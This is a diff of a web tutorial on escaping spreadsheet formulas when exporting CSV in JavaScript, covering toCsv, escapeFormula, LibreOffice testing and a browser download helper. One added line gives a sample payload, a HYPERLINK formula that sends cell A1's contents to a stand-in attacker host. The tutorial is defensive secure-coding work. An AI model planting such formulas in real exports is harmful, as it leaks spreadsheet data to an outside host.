@@ -35,6 +35,11 @@ const csv = rows.map((row) =&gt; row.join(&quot;,&quot;)).join(&quot;\r\n&quot;)
 // Name,Note
 // Ana,=1+2
 </code></pre>
+<p><code>=1+2</code> only shows the mechanism. CWE-1236 gives <code>=HYPERLINK(link_location, [friendly_name])</code> as an example of what an attacker uses. A note like this one, exported the naive way, became a <code>HYPERLINK</code> formula that reads cell A1 when our tests opened the file in LibreOffice Calc: the cell shows "Details", and a click opens an address that contains the value of A1.</p>
+<pre><code>// A note a user could type into your app. Opened as a formula, the cell
+// shows a &quot;Details&quot; link whose address carries the value of cell A1.
+const note = &#x27;=HYPERLINK(&quot;https://attacker.example/?d=&quot;&amp;A1,&quot;Details&quot;)&#x27;;
+</code></pre>
 <p><strong>What you get:</strong> <code>toCsv(rows)</code>, about 25 lines of plain JavaScript with no dependencies. It escapes every text cell that starts like a formula, writes JavaScript numbers as plain digits, and can be undone exactly when you read your own file back.</p>
 <p><strong>What we tested:</strong> every result below is checked by <a href="https://github.com/shoheitaro003/sheetsift/blob/main/tests/article-examples.cjs">our tests</a> (named <code>fi:</code>) in Node 22 and Chromium, reading files with SheetJS 0.18.5 and 0.20.3 and opening them with LibreOffice Calc 24.2. We did not test Excel or Google Sheets; check one exported file in the app your users open.</p>
 
@@ -63,6 +68,7 @@ function escapeFormula(text) {
   return FORMULA_START.test(text) || text.startsWith(&quot;&#x27;&quot;) ? &quot;&#x27;&quot; + text : text;
 }
 </code></pre>
+<p>Text that already starts with a quote, such as <code>'hi</code>, gets a second one (<code>''hi</code>). That costs a visible extra quote in the spreadsheet; it buys an exact undo in step 3. If you never read your exports back, drop <code>|| text.startsWith("'")</code> and those cells stay as typed.</p>
 <h3>What the escaped cell looks like</h3>
 <p>The quote does not disappear. In LibreOffice Calc 24.2 the cell shows <code>'=1+2</code> as text, with the quote visible, and nothing is calculated. Each line in the table is checked by our tests:</p>
 <div class="table">
@@ -82,7 +88,7 @@ function escapeFormula(text) {
 # on, and save the result as export.xlsx so you can inspect the cells.
 soffice --headless --infilter=&quot;CSV:44,34,76,1&quot; --convert-to xlsx export.csv
 </code></pre>
-<p>The filter options are, in order, the field separator (44, a comma), the text delimiter (34, a double quote), the character set (76, UTF-8) and the line to start on. Leaving out the 13th option, "Import as formulas", means it is on, "to keep the behaviour of old versions' options string" (<a href="https://help.libreoffice.org/latest/ka/text/shared/guide/csv_params.html">LibreOffice Help: CSV Filter Options</a>, English text, no date, read 2026-12-14).</p>
+<p>The filter options are, in order, the field separator (44, a comma), the text delimiter (34, a double quote), the character set (76, UTF-8) and the line to start on. Leaving out the 13th option, "Import as formulas", turns it on, so that option strings written for older versions keep working (<a href="https://help.libreoffice.org/latest/en-US/text/shared/guide/csv_params.html">LibreOffice Help: CSV Filter parameters</a>, LibreOffice 26.8 Help, no date, read 2026-12-14).</p>
 
 <h3>If you already use a CSV library</h3>
 <p>Check for a built-in option before writing your own. None of these offers the matching unescape from step 3.</p>
@@ -100,7 +106,7 @@ soffice --headless --infilter=&quot;CSV:44,34,76,1&quot; --convert-to xlsx expor
 
 <h2>Step 2: write the CSV</h2>
 <p><code>csvField</code> turns one value into one field. Only strings are escaped. A JavaScript number is written as digits, so a balance of <code>-5</code> stays <code>-5</code>, not <code>'-5</code>, and a spreadsheet can still add it up.</p>
-<p>This is a deliberate exception to OWASP's rule that no cell may begin with <code>-</code> or <code>+</code>. The text JavaScript prints for a finite number, such as <code>-5</code>, <code>-1e-7</code> or <code>1e+21</code>, contains only digits, <code>-</code>, <code>+</code>, <code>.</code> and <code>e</code>: no function name, parentheses or cell reference. If a security review checks strictly against OWASP's list, pass numbers as strings and they are escaped like any other text.</p>
+<p>This is a deliberate exception to OWASP's rule that no cell may begin with <code>-</code> or <code>+</code>. The text JavaScript prints for a finite number, such as <code>-5</code>, <code>-1e-7</code> or <code>1e+21</code>, contains only digits, <code>-</code>, <code>+</code>, <code>.</code> and <code>e</code>: no function name, parentheses or cell reference. That reasoning is ours, not a rule from a source. What we checked: SheetJS reads these numbers back as the same numbers, and LibreOffice Calc reads <code>"-5"</code> as the number -5. If a security review checks strictly against OWASP's list, pass numbers as strings and they are escaped like any other text.</p>
 <p>Anything that is not a string, a finite number, <code>null</code> or <code>undefined</code> throws: dates, booleans, objects and <code>NaN</code>. There is no single right way to write a date or a boolean, and a silent guess would be worse than an error.</p>
 <pre><code>// One value to one CSV field. Strings are escaped. Finite numbers are
 // written as JavaScript prints them, so -5 stays a number. Anything else
@@ -119,7 +125,8 @@ function csvField(value) {
 
 function toCsv(rows, separator = &quot;,&quot;) {
   if (![&quot;,&quot;, &quot;;&quot;, &quot;\t&quot;, &quot;|&quot;].includes(separator)) throw new RangeError(&quot;Use , ; tab or |&quot;);
-  return rows.map((row) =&gt; row.map(csvField).join(separator)).join(&quot;\r\n&quot;) + &quot;\r\n&quot;;
+  // Every row ends with CRLF, so no rows give an empty file.
+  return rows.map((row) =&gt; row.map(csvField).join(separator) + &quot;\r\n&quot;).join(&quot;&quot;);
 }
 </code></pre>
 <pre><code>const rows = [
@@ -134,8 +141,23 @@ console.log(toCsv(rows));
 // &quot;Ben&quot;,&quot;&#x27;+81 3 1234 5678&quot;,&quot;12.5&quot;
 // &quot;Cy&quot;,&quot;Said &quot;&quot;hi&quot;&quot;, then left&quot;,&quot;&quot;
 </code></pre>
-<p>Rows end with <code>\r\n</code>. The separator can be <code>,</code>, <code>;</code>, tab or <code>|</code>; use <code>";"</code> if your users' spreadsheets expect it. Anything else throws a <code>RangeError</code>, because a separator such as <code>=</code> or a space could itself start a cell.</p>
+<p>Every row ends with <code>\r\n</code>, and an empty list of rows gives an empty file. The separator can be <code>,</code>, <code>;</code>, tab or <code>|</code>; use <code>";"</code> if your users' spreadsheets expect it. Anything else throws a <code>RangeError</code>, because a separator such as <code>=</code> or a space could itself start a cell.</p>
 <p>Our tests read the output back with SheetJS for each separator: no cell is a formula, and after step 3 every string is the original text. Escaping only stops formulas; readers still convert text that looks like a number, date or boolean. With default options, SheetJS <code>sheet_to_json</code> gives <code>"0012"</code> as the number 12 and <code>"TRUE"</code> as <code>true</code>; reading the file with <code>XLSX.read(csv, { type: "string", raw: true })</code> keeps them as text. A <code>\r\n</code> inside a value comes back as <code>\n</code> in SheetJS 0.18.5 and as <code>\r\n</code> in 0.20.3.</p>
+<p>In the browser, save the text as a file with a Blob and a temporary link. Our tests click it in Chromium, the only browser we tested, and compare the downloaded file with <code>toCsv(rows)</code>:</p>
+<pre><code>// Browser only: save the text from toCsv as a file.
+function downloadCsv(csv, filename) {
+  const blob = new Blob([csv], { type: &quot;text/csv;charset=utf-8&quot; });
+  const url = URL.createObjectURL(blob);
+  const link = document.createElement(&quot;a&quot;);
+  link.href = url;
+  link.download = filename;
+  link.click();
+  // Release the blob after the click has started the download.
+  setTimeout(() =&gt; URL.revokeObjectURL(url), 0);
+}
+
+downloadCsv(toCsv(rows), &quot;export.csv&quot;);
+</code></pre>
 <p>The table shows what <code>csvField</code> writes. Read the field without its outer quotes to see the text a spreadsheet gets.</p>
 <div class="table">
 <table>
@@ -147,7 +169,7 @@ console.log(toCsv(rows));
 <tr class="fi" data-value='"-5"' data-field='"\"&#39;-5\""'><td><code>"-5"</code> (string)</td><td><code>"'-5"</code></td><td>A string, so it is escaped; it becomes text</td></tr>
 <tr class="fi" data-value='-5' data-field='"\"-5\""'><td><code>-5</code> (number)</td><td><code>"-5"</code></td><td>A number, written as digits</td></tr>
 <tr class="fi" data-value='"\t=1+2"' data-field='"\"&#39;\t=1+2\""'><td><code>"\t=1+2"</code></td><td><code>"'\t=1+2"</code></td><td>Starts with a tab</td></tr>
-<tr class="fi" data-value='"\r=1+2"' data-field='"\"&#39;\r=1+2\""'><td><code>"\r=1+2"</code></td><td><code>"'\r=1+2"</code></td><td>Starts with a carriage return</td></tr>
+<tr class="fi" data-value='"\r=1+2"' data-field='"\"&#39;\r=1+2\""'><td><code>"\r=1+2"</code></td><td><code>"'\r=1+2"</code></td><td>Starts with a carriage return; inside the quotes it stays part of the cell</td></tr>
 <tr class="fi" data-value='"&#39;hi"' data-field='"\"&#39;&#39;hi\""'><td><code>"'hi"</code></td><td><code>"''hi"</code></td><td>Starts with a quote; escaped so step 3 can undo it</td></tr>
 <tr class="fi" data-value='"O&#39;Brien"' data-field='"\"O&#39;Brien\""'><td><code>"O'Brien"</code></td><td><code>"O'Brien"</code></td><td>Quote not at the start</td></tr>
 <tr class="fi" data-value='"Ana, =1+2"' data-field='"\"Ana, =1+2\""'><td><code>"Ana, =1+2"</code></td><td><code>"Ana, =1+2"</code></td><td>Quoting keeps it one cell, starting with <code>A</code></td></tr>
@@ -188,11 +210,11 @@ function unescapeFormula(text) {
 
 <h2>Limits</h2>
 <ul>
-<li><strong>One list of characters.</strong> The function follows OWASP's list. Other first characters, such as a space, a line feed (<code>\n</code>), a no-break space or the full-width equals sign <code>\uff1d</code> (&#xff1d;), are left alone. If you want to be stricter, add them to <code>FORMULA_START</code>; <code>unescapeFormula</code> uses the same pattern, so the round trip still holds (tested).</li>
+<li><strong>One list of characters.</strong> The function follows OWASP's list. Other first characters, such as a space, a line feed (<code>\n</code>), a no-break space or the full-width equals sign <code>\uff1d</code> (&#xff1d;), are left alone. If you want to be stricter, add them to <code>FORMULA_START</code> itself, not to a copy: <code>unescapeFormula</code> reads the same constant, so the round trip still holds (tested).</li>
 <li><strong>Numbers are written as JavaScript prints them</strong>, with a dot as the decimal mark. Writing them for a locale that uses a decimal comma is not covered; see our post on <a href="../parse-european-number-formats-javascript/">European number formats</a> for the reading side.</li>
 <li><strong>CSV only.</strong> If you export .xlsx with SheetJS, a string such as <code>=1+2</code> in <code>aoa_to_sheet</code> is written as a text cell, not a formula (checked by writing and reading the file with SheetJS). Do not escape those strings, or the quote becomes part of the text.</li>
 <li><strong>Importing other people's files.</strong> When you read a CSV with SheetJS, a cell starting with <code>=</code> comes back with a formula in its <code>f</code> property. In SheetJS 0.18.5 it has no value, so <code>sheet_to_json</code> gives an empty cell and the text is lost without an error; 0.20.3 keeps the text as the value. If users upload CSV files, look for cells with an <code>f</code> property and show them to the user.</li>
-<li><strong>Not covered:</strong> Excel and Google Sheets behaviour, character encoding and Excel's handling of UTF-8 (see our post on <a href="../decode-shift-jis-windows-1252-utf-16-csv-javascript/">legacy encodings</a>), and other risks in uploaded spreadsheets.</li>
+<li><strong>Not covered:</strong> Excel and Google Sheets behaviour, a byte order mark for Excel, character encoding and Excel's handling of UTF-8 (see our post on <a href="../decode-shift-jis-windows-1252-utf-16-csv-javascript/">legacy encodings</a>), and other risks in uploaded spreadsheets.</li>
 </ul>
 
 <div class="cta">
